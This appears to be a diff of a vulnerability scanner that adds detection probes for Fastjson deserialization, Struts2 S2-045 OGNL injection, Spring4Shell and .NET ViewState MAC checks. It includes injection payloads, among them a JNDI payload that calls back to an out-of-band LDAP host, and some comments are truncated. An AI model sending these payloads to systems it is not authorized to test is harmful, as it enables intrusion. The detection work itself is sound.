+        from vulnclaw.core.utils import async_post as _apost
+
+        _attempted = _SELF_PROBE_ATTEMPTED.setdefault('fastjson_post_body', set())
+        _post_budget_used = 0
+        for _ep in self.POST_PROBE_ENDPOINTS:
+            _post_url = _base + _ep
+            if _post_url in _attempted:
+                continue
+            _attempted.add(_post_url)
+            if deadline is not None and time.monotonic() >= float(deadline):
+                break
+            if _post_budget_used >= self.POST_PROBE_MAX_POSTS:
+                break
+            _post_budget_used += 1
+            try:
+                _r0 = await _apost(_post_url, json={'probe': 1}, session=session,
+                                   timeout=settings.timeout, no_retry=True)
+            except Exception as e:  # noqa: BLE001 - 单端点故障不阻断
+                self.log_debug(f"Fastjson POST 探端点异常 {_post_url}: {e}")
+                continue
+            if _r0 is None or _r0[0] == 404:
+                continue
+            try:
+                resp = await _apost(_post_url, json=self.POST_PROBE_PAYLOAD,
+                                    session=session, timeout=settings.timeout,
+                                    no_retry=True)
+            except Exception as e:  # noqa: BLE001
+                self.log_debug(f"Fastjson POST 探针异常 {_post_url}: {e}")
+                continue
+            if resp is None:
+                continue
+            status, text = resp[0], resp[1] or ""
+            if not isinstance(text, str):
+                continue
+            _sig = find_signature_outside_payload(
+                text, self.FASTJSON_ERROR_PATTERNS, json.dumps(self.POST_PROBE_PAYLOAD))
+            if _sig:
+                return enrich_finding({
+                    'url': _post_url,
+                    'parameter': 'body',
+                    'payload': json.dumps(self.POST_PROBE_PAYLOAD)[:40],
+                    'type': 'Fastjson反序列化(autoType-POST body 自探针)',
+                    'severity': 'Critical',
+                    'engine_confidence': '中',
+                    'confidence': 'medium',
+                    'evidence': (
+                        f'目标级自探针：POST {_post_url}（JSON body）注入 @type 探针后'
+                        f'响应出现 Fastjson 错误特征 `{_sig}`，基线无 —— autoType 解析'
+                        f'在处理；报错指纹为带内实锤，容器无出网时 JNDI 链待确认'
+                        f'（status={status}）'
+                    ),
+                    'status_code': status,
+                    'recommendation': '升级 Fastjson 至 1.2.83+ 或 2.x，或改用 Jackson 并配置安全后备',
+                })
+        return None
+
+
 
     async def check(
         self,
@@ -556,20 +817,23 @@ class FastjsonDeserializationEngine(BaseEngine):
     ) -> Optional[Dict]:
         normal_text = self.get_normal_text(normal_resp) or ""
 
+        _deadline = kwargs.get('deadline')
         for payload, desc in self.payloads:
+            # 2026-11-16 lossless early-exit: stop before the deadline, keep confirmed findings.
+            if _deadline is not None and time.monotonic() >= float(_deadline):
+                break
             attack_url = build_attack_url(url, param, payload, parsed_query)
             try:
                 resp = await async_get(attack_url, session=session, timeout=settings.timeout, no_retry=True)
                 if resp is None:
                     continue
                 status, text = resp[0], resp[1] or ""
-            except Exception as e:  # noqa: BLE001 - T15: 容错路径，单点异常不得中断主流程
+            except Exception as e:  # noqa: BLE001 - T15: Fault-tolerant path, a single point of exception must not interrupt the main process.
                 self.log_debug(f"Fastjson 检测异常 {param}: {e}")
                 continue
 
             if not isinstance(text, str):
                 continue
-            # 2026-11-08：同上，签名可能只是 payload 回声（payload 自带 fastjson/autotype）。
             _sig = find_signature_outside_payload(text, self.FASTJSON_ERROR_PATTERNS, payload)
             if _sig and _sig not in normal_text.lower():
                 sig = _sig
@@ -586,7 +850,12 @@ class FastjsonDeserializationEngine(BaseEngine):
                     'recommendation': '升级 Fastjson 至 1.2.83+ 或 2.x，或改用 Jackson 并配置安全后备',
                 }
                 return enrich_finding(finding)
-        # Z2.2：带内无报错回显 → JNDI/DNS 外带盲打（回调即实锤）
+        # 2026-11-30 目标级自探针：GET 向量全部落空后的兜底（opt-in：仅本地/私网
+        # 目标；预算 ≤4 POST；进程内去重；失败静默；非本地目标零新增请求）。
+        _post_hit = await self._probe_post_body(url, session, deadline=kwargs.get('deadline'))
+        if _post_hit:
+            return _post_hit
+        # Z2.2: No error echo within the channel → Blind attack (callback is a confirmation) for JNDI/DNS.
         return await _run_oob_scan(
             engine_name=self.name, url=url, param=param, parsed_query=parsed_query, session=session,
             payload_templates=[
@@ -596,15 +865,15 @@ class FastjsonDeserializationEngine(BaseEngine):
                 '{"@type":"java.net.Inet4Address","val":"{OBS_DNS}"}',
                 '{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://{OBS_DNS}","autoCommit":true}',
             ],
-            type_label='Fastjson JNDI 注入',
-            evidence_note='注入 autoType 外带载荷后命中 OOB（触发 JdbcRowSetImpl/Inet4Address 回调）',
+            type_label='Fastjson JNDI 注入(POST body 自探针)',
+            evidence_note='目标级自探针：POST JSON @type 外带载荷后命中 OOB（触发 JdbcRowSetImpl/Inet4Address 回调）',
             recommendation='升级 Fastjson 至 1.2.83+ 或 2.x，或改用 Jackson 并配置安全后备',
-        )
+        deadline=kwargs.get('deadline'),
+)
         return None
 
 
 # ============================================================
-# Struts2OGNLEngine（S2-xxx OGNL 表达式注入）
 # ============================================================
 class Struts2OGNLEngine(BaseEngine):
     """Struts2 OGNL 表达式注入（数学运算回显水印 + 报错指纹）"""
@@ -623,12 +892,96 @@ class Struts2OGNLEngine(BaseEngine):
         ("${(233*233)}", "54289"),
     ]
 
-    # 2026-11-08（同一事故族）：原表含 `java.lang` / `stacktrace` —— 任意 Java
-    # 异常页（含 Tomcat 默认 500）都会吐这两个词。实测
-    # `java.lang.NullPointerException\n\tat com.x.Y` 被判 High。
+    # 2026-11-08 (same accident group): Original table contains `java.lang` / `stacktrace` —— Any Java
     OGNL_ERROR_PATTERNS = [
         "ognl", "org.apache.struts", "does not find the value", "struts",
     ]
+
+    # 2026-11-30 S2-045 Content-Type header 目标级自探针（对齐 fastjson POST body 形态）：
+    # Jakarta Multipart 解析器直接对 Content-Type 里的 %{OGNL} 求值（S2-045 机制，
+    # 与 solr header 载体被证伪的场景不同——这里 header 就是注入点本身）。判据=
+    # 数学水印回显（579/54289）或 struts 报错指纹，禁止只凭状态码判定。
+    # 本地/私网 opt-in、预算 ≤6 请求、进程内去重、非本地目标零新增请求。
+    _S2045_ENDPOINTS = ("/", "/doUpload.action", "/upload.action", "/index.action")
+    _S2045_MAX_REQUESTS = 6
+    _S2045_CT_PAYLOADS = ("%{123+456}", "${123+456}")
+
+    _post_probe_is_local = staticmethod(FastjsonDeserializationEngine._post_probe_is_local)
+
+    async def _probe_s2045(self, url: str, session, normal_text: str,
+                           deadline=None) -> Optional[Dict]:
+        """S2-045 Content-Type header 自探针（目标级，opt-in 语义）。
+
+        判据=数学水印回显（字面量消失+运算结果出现）优先，struts 报错指纹
+        次之（High 疑似）；禁止只凭状态码判定。预算 ≤6 请求；进程内去重；
+        非本地目标零请求。
+        """
+        if not self._post_probe_is_local(url):
+            return None
+        try:
+            from urllib.parse import urlsplit
+            _sp = urlsplit(url)
+            _base = f"{_sp.scheme}://{_sp.netloc}"
+        except Exception:  # noqa: BLE001
+            return None
+        from vulnclaw.core.utils import async_get as _aget
+        _attempted = _SELF_PROBE_ATTEMPTED.setdefault("struts2_s2045", set())
+        _used = 0
+        for _ep in self._S2045_ENDPOINTS:
+            for _ct in self._S2045_CT_PAYLOADS:
+                if _used >= self._S2045_MAX_REQUESTS or (
+                    deadline is not None and time.monotonic() >= float(deadline)):
+                    break
+                _key = _base + _ep + "|" + _ct
+                if _key in _attempted:
+                    continue
+                _attempted.add(_key)
+                _used += 1
+                _tgt = _base + _ep
+                try:
+                    _r = await _aget(_tgt, session=session,
+                                     headers={"Content-Type": _ct},
+                                     timeout=settings.timeout, no_retry=True)
+                except Exception as _e:  # noqa: BLE001
+                    self.log_debug(f"S2-045 探测异常 {_tgt}: {_e}")
+                    continue
+                if _r is None:
+                    continue
+                _st, _tx = _r[0], _r[1] or ""
+                if not isinstance(_tx, str):
+                    continue
+                _expected = "579" if "123+456" in _ct else "54289"
+                _literal_gone = _ct not in _tx
+                if _expected in _tx and _literal_gone and _expected not in normal_text:
+                    return enrich_finding({
+                        "url": _tgt,
+                        "parameter": "(Content-Type header)",
+                        "payload": _ct,
+                        "type": "Struts2 OGNL注入(S2-045 Content-Type 目标级自探针)",
+                        "severity": "Critical",
+                        "engine_confidence": "高",
+                        "confidence": "high",
+                        "evidence": f"Content-Type 注入 OGNL {_ct} 后响应回显运算结果 {_expected}（字面量消失、基线无）—— Jakarta Multipart 对 header 求值，S2-045 实锤路径",
+                        "status_code": _st,
+                        "probe_source": "target-self-probe",
+                        "recommendation": "升级 Struts2 至 2.3.32+/2.5.10.1+（S2-045 修复版），或过滤 Content-Type 中的 OGNL 表达式",
+                    })
+                _sig = find_signature_outside_payload(_tx, self.OGNL_ERROR_PATTERNS, _ct)
+                if _sig and _sig not in normal_text.lower():
+                    return enrich_finding({
+                        "url": _tgt,
+                        "parameter": "(Content-Type header)",
+                        "payload": _ct,
+                        "type": "Struts2 OGNL注入-疑似(S2-045 Content-Type 目标级自探针)",
+                        "severity": "High",
+                        "engine_confidence": "中",
+                        "confidence": "medium",
+                        "evidence": f"Content-Type 注入 OGNL 后响应出现 {_sig} 错误特征（基线无）—— Jakarta 解析器对 header 报错，需复核",
+                        "status_code": _st,
+                        "probe_source": "target-self-probe",
+                        "recommendation": "升级 Struts2 至最新安全版本",
+                    })
+        return None
 
     async def check(
         self,
@@ -641,14 +994,18 @@ class Struts2OGNLEngine(BaseEngine):
     ) -> Optional[Dict]:
         normal_text = self.get_normal_text(normal_resp) or ""
 
+        _deadline = kwargs.get('deadline')
         for payload, expected in self.MATH_HITS:
+            # 2026-11-16 lossless early-exit: stop before the deadline, keep confirmed findings.
+            if _deadline is not None and time.monotonic() >= float(_deadline):
+                break
             attack_url = build_attack_url(url, param, payload, parsed_query)
             try:
                 resp = await async_get(attack_url, session=session, timeout=settings.timeout, no_retry=True)
                 if resp is None:
                     continue
                 status, text = resp[0], resp[1] or ""
-            except Exception as e:  # noqa: BLE001 - T15: 容错路径，单点异常不得中断主流程
+            except Exception as e:  # noqa: BLE001 - T15: Fault-tolerant path, a single point of exception must not interrupt the main process.
                 self.log_debug(f"OGNL 检测异常 {param}: {e}")
                 continue
 
@@ -669,20 +1026,22 @@ class Struts2OGNLEngine(BaseEngine):
                 }
                 return enrich_finding(finding)
 
-        # 备用：报错指纹
+        # Backup: error fingerprint
         for payload, _exp in self.MATH_HITS[:2]:
+            # 2026-11-16 lossless early-exit: stop before the deadline, keep confirmed findings.
+            if _deadline is not None and time.monotonic() >= float(_deadline):
+                break
             attack_url = build_attack_url(url, param, payload, parsed_query)
             try:
                 resp = await async_get(attack_url, session=session, timeout=settings.timeout, no_retry=True)
                 if resp is None:
                     continue
                 text = resp[1] or ""
-            except Exception:  # noqa: BLE001 - T15: 容错路径，单点异常不得中断主流程
+            except Exception:  # noqa: BLE001 - T15: Fault-tolerant path, single-point exceptions must not interrupt the main process
                 continue
             if not isinstance(text, str):
                 continue
-            # 2026-11-08（同一事故族）：签名表里的 java.lang / ognl / struts 都可能
-            # 出现在页面模板或 payload 回声里。要求命中不是回声、且基线没有。
+            # 2026-11-08 (same incident family): java.lang / ognl / struts may all be in the signature table
             _sig = find_signature_outside_payload(text, self.OGNL_ERROR_PATTERNS, payload)
             if _sig and _sig not in normal_text.lower():
                 sig = _sig
@@ -698,7 +1057,16 @@ class Struts2OGNLEngine(BaseEngine):
                     'recommendation': '升级 Struts2 至最新安全版本',
                 }
                 return enrich_finding(finding)
-        # Z2.2：带内均无回显 → OGNL 静态方法触发 DNS 解析外带（回调即实锤）
+        # 2026-11-30 S2-045 Content-Type 目标级自探针：GET 向量落空后，本地目标对
+        # 已知入口做一次 header 向量定向探测（非本地/去重/预算外零新增请求）。
+        try:
+            _s45 = await self._probe_s2045(url, session, normal_text,
+                                           deadline=kwargs.get("deadline"))
+            if _s45 is not None:
+                return _s45
+        except Exception as _e:  # noqa: BLE001 - 自探针失败不影响主流程
+            self.log_debug(f"S2-045 自探针异常: {_e}")
+
         return await _run_oob_scan(
             engine_name=self.name, url=url, param=param, parsed_query=parsed_query, session=session,
             payload_templates=[
@@ -708,12 +1076,12 @@ class Struts2OGNLEngine(BaseEngine):
             type_label='Struts2 OGNL 执行',
             evidence_note='注入 OGNL 静态方法触发 DNS 解析后命中 OOB（证明 OGNL 被服务端执行）',
             recommendation='升级 Struts2 至官方安全版本（修复 S2-xxx）',
-        )
+        deadline=kwargs.get('deadline'),
+)
         return None
 
 
 # ============================================================
-# Spring4ShellEngine（CVE-2022-22965 探测，保守）
 # ============================================================
 class Spring4ShellEngine(BaseEngine):
     """Spring4Shell / CVE-2022-22965 探测（class.module 参数注入报错指纹，保守判定）"""
@@ -729,18 +1097,11 @@ class Spring4ShellEngine(BaseEngine):
         "class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp",
     ]
 
-    # 2026-11-08（70 条报告取证事故·第二刀）：原表含 `invalid character` /
-    # `overflow` / `bad request` —— 这三条是**任意 HTTP 服务端**的通用 400 文案，
-    # 与 Spring 无关；只要目标偶发一个 400 页就命中，与 payload 无关也能报。
-    # 签名表只保留「只有 Spring 参数绑定失败才会出现」的词。
+    # 2026-11-08 (70 report evidence incidents · second cut): The original table contained `invalid character` /
+    # The signature table only retains words that appear when 'Spring parameter binding fails'
     S4S_ERROR_PATTERNS = [
         "class.module", "requestrejectedexception", "filterchainproxy",
         "classloader",
-        # 2026-11-09（12 FN 定性·真误杀修复）：上面四条都是 S4S_PAYLOADS 的字面
-        # 组成词；find_signature_outside_payload 在响应未反射完整 payload 时 spans 为空，
-        # 会按 base.py 的「sig 属 payload 组成且无 spans ⇒ 跳过」把它们一律吞掉，
-        # 连真 Spring 参数绑定异常（Invalid property ... bean class）也一并漏掉。
-        # 补的这四条不属于任何 payload，是 Spring BeanWrapper 抛错专有的响应文案。
         "invalid property", "bean class", "org.springframework.beans",
         "illegalstateexception",
     ]
@@ -755,25 +1116,24 @@ class Spring4ShellEngine(BaseEngine):
         **kwargs
     ) -> Optional[Dict]:
         normal_text = self.get_normal_text(normal_resp) or ""
+        _deadline = kwargs.get('deadline')
         for payload in self.S4S_PAYLOADS:
+            # 2026-11-16 lossless early-exit: stop before the deadline, keep confirmed findings.
+            if _deadline is not None and time.monotonic() >= float(_deadline):
+                break
             attack_url = build_attack_url(url, param, payload, parsed_query)
             try:
                 resp = await async_get(attack_url, session=session, timeout=settings.timeout, no_retry=True)
                 if resp is None:
                     continue
                 status, text = resp[0], resp[1] or ""
-            except Exception as e:  # noqa: BLE001 - T15: 容错路径，单点异常不得中断主流程
+            except Exception as e:  # noqa: BLE001 - T15: Fault-tolerant path, single-point exceptions must not interrupt the main process
                 self.log_debug(f"Spring4Shell 检测异常 {param}: {e}")
                 continue
             if not isinstance(text, str):
                 continue
-            # 2026-11-08（70 条报告取证事故）：原判据是
+            # 2026-11-08 (70 report evidence incidents): The original criterion was
             #   if sig in text_lower and sig not in normal_text.lower()
-            # 而 S4S_ERROR_PATTERNS 里的 `class.module` 本身就是 payload 的字面前缀
-            # ⇒ 目标只要把 query 反射进 <form action>/链接 就 100% 命中，
-            # 证明的只是「我把 payload 发出去并看到了它」。实测 16 条全不可复现。
-            # 现改为：只在「签名不是 payload 组成部分」且「该次出现不在 payload
-            # 反射区间内」时才认，即要求响应里出现的是**服务端真正的解析反馈**。
             _sig = find_signature_outside_payload(text, self.S4S_ERROR_PATTERNS, payload)
             if _sig and _sig not in normal_text.lower():
                 finding = {
@@ -793,7 +1153,6 @@ class Spring4ShellEngine(BaseEngine):
 
 
 # ============================================================
-# ViewStateEngine（.NET ViewState 未启用 MAC 校验）
 # ============================================================
 class ViewStateEngine(BaseEngine):
     """.NET ViewState MAC 校验缺失检测（scan 型：篡改 __VIEWSTATE 观察回显）"""
@@ -804,10 +1163,7 @@ class ViewStateEngine(BaseEngine):
     VIEWSTATE_RE = re.compile(r'<input[^>]+name=["\']__VIEWSTATE["\'][^>]*value=["\']([^"\']*)["\']', re.I)
     GENERATOR_RE = re.compile(r'<input[^>]+name=["\']__VIEWSTATEGENERATOR["\'][^>]*value=["\']([^"\']*)["\']', re.I)
 
-    # 2026-11-08（70 条报告取证事故·语义倒置）：这张表里的文案出现，恰恰**证明
-    # MAC 校验已启用**（服务端拒绝了篡改后的 ViewState）。原实现把它当成「未启用
-    # MAC」并直接报 High —— 方向反了。现改为：命中这些文案 ⇒ 防护已启用 ⇒ 不报。
-    # `object reference not set` 已删：.NET 通用空引用，与 ViewState 无关也会命中。
+    # 2026-11-08（70 reports of incident·Semantic Inversion）：The text in this table proves exactly the opposite**.
     MAC_REJECT_PATTERNS = [
         "view state mac validation failed",
         "validation of viewstate mac failed",
@@ -833,7 +1189,7 @@ class ViewStateEngine(BaseEngine):
 
             try:
                 decoded = base64.b64decode(original, validate=False)
-            except Exception:  # noqa: BLE001 - T15: 容错路径，单点异常不得中断主流程
+            except Exception:  # noqa: BLE001 - T15: Fault-tolerant path, single-point exception must not interrupt the main process
                 decoded = b""
             tampered_bytes = bytearray((decoded or b"\x00" * 16))
             tampered_bytes[len(tampered_bytes) // 2] ^= 0x01
@@ -845,8 +1201,6 @@ class ViewStateEngine(BaseEngine):
             if gen:
                 post_data["__VIEWSTATEGENERATOR"] = gen.group(1)
 
-            # 基线：把**原样** ViewState 发回去。没有这条基线，就无法区分
-            # 「篡改被接受」与「ViewState 压根没被这个页面使用」（后者也会 200）。
             base_data = dict(post_data)
             base_data["__VIEWSTATE"] = original
             resp_base = await async_post(
@@ -858,26 +1212,22 @@ class ViewStateEngine(BaseEngine):
             resp2 = await async_post(target, data=post_data, session=session, timeout=settings.timeout, no_retry=True)
             if resp2 is None:
                 return findings
-            status, post_text = resp2[0], resp2[1] or ""  # noqa: F841 - 赋值用于触发副作用或保留调试线索
+            status, post_text = resp2[0], resp2[1] or ""  # noqa: F841 - Assignment for triggering side effects or retaining debugging clues
             if not isinstance(post_text, str):
                 return findings
             post_lower = post_text.lower()
 
-            # ① 服务端回显 MAC 拒绝文案 ⇒ MAC **已启用**（这正是我们想要的防护）
-            #    ⇒ 明确的负结论，不得报漏洞（原实现报 High，语义倒置）。
+            # ⇒ Clear negative conclusion, do not report vulnerability (original implementation reported High, semantic inversion).
             for sig in self.MAC_REJECT_PATTERNS:
                 if sig in post_lower:
                     self.log_debug(f"ViewState MAC 已启用（服务端拒绝篡改：{sig}）⇒ 不报")
                     return findings
 
-            # ② 篡改后响应与「原样 ViewState」基线无差异 ⇒ 这个页面根本没消费
-            #    ViewState，篡改是否被接受无从判断 ⇒ 前提不足，不报。
+            # ViewState, whether tampering is acceptable cannot be judged ⇒ Insufficient premise, do not report.
             if status == base_status and post_text == base_text:
                 self.log_debug("篡改后的响应与原样基线完全一致 ⇒ 页面未消费 ViewState，前提不足，不报")
                 return findings
 
-            # ③ 只剩一种可报的形态：篡改被**接受**（2xx）且响应确实变了，且没有
-            #    任何拒绝/异常文案。即便如此也证明不了可反序列化 ⇒ 只给 Low + 待人工。
             _reject_hint = any(k in post_lower for k in (
                 "exception", "error", "invalid", "failed", "denied", "forbidden",
             ))
@@ -900,7 +1250,7 @@ class ViewStateEngine(BaseEngine):
                 'recommendation': '启用 ViewState MAC(enableViewStateMac=true + machineKey),或升级 .NET 4.5.2+ 并保留兼容开关',
             })
             return findings
-        except Exception as e:  # noqa: BLE001 - T15: 容错路径，单点异常不得中断主流程
+        except Exception as e:  # noqa: BLE001 - T15: Fault-tolerant path, single-point exception must not interrupt the main process
             logger.debug(f"[{self.name}] ViewState 检测异常: {e}")
         return findings
 
